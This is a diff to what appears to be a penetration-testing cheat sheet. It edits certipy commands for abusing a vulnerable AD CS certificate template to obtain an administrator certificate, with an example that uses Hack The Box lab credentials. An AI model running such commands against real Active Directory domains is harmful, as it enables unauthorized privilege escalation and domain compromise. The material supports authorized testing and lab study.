@@ -376,10 +376,10 @@ certipy find -u '{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}' -p '{{PASSWORD}}' -dc-ip {
 # -upn (name of the account in e-mail format, e.g: adminstrator@domain.local)
 
 # step 1: request a certificate using the vulnerable template for the administrator user
-certipy req -u "{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}" -p "{{PASSWORD}}" -dc-ip "{{RHOST}}" -target "{{RHOST}}" -ca 'ca_name' -template 'vulnerable template' -upn 'administrator@{{DOMAIN}}.{{ROOTDNS}}'
+certipy req -u '{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}' -p '{{PASSWORD}}' -dc-ip '{{RHOST}}' -target "{{RHOST}}" -ca '{{CA-NAME}}' -template '<VULNERABLE_TEMPLATE>' -upn 'administrator@{{DOMAIN}}.{{ROOTDNS}}' -sid '{{DOMAIN-SID}}-500'
 
 # for example:
-certipy # certipy req -u "Ryan.Cooper@sequel.htb" -p "NuclearMosquito3" -dc-ip "10.129.228.253" -target "10.129.228.253" -ca 'sequel-DC-CA' -template 'UserAuthentication' -upn 'administrator@sequel.htb'
+# certipy req -u 'Ryan.Cooper@sequel.htb' -p 'NuclearMosquito3' -dc-ip '10.129.228.253' -target '10.129.228.253' -ca 'sequel-DC-CA' -template 'UserAuthentication' -upn 'administrator@sequel.htb'
 
 # returns the administrator.pfx file in the current directory
 
